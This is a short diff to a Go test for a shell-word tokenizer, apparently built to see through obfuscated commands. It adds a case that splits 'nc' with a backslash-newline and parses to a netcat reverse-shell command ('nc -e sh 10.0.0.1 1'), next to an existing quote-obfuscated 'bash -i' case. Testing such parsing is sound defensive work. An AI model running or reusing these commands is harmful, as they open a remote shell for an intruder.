@@ -64,6 +64,7 @@ func TestNextShellWord(t *testing.T) {
 		{`'b'ash"" -i`, []string{"bash", "-i"}},
 		{`"open`, []string{"open"}},
 		{`end\`, []string{"end"}},
+		{"n\\\nc -e sh 10.0.0.1 1", []string{"nc", "-e", "sh", "10.0.0.1", "1"}},
 	} {
 		var got []string
 		for pos := 0; ; {
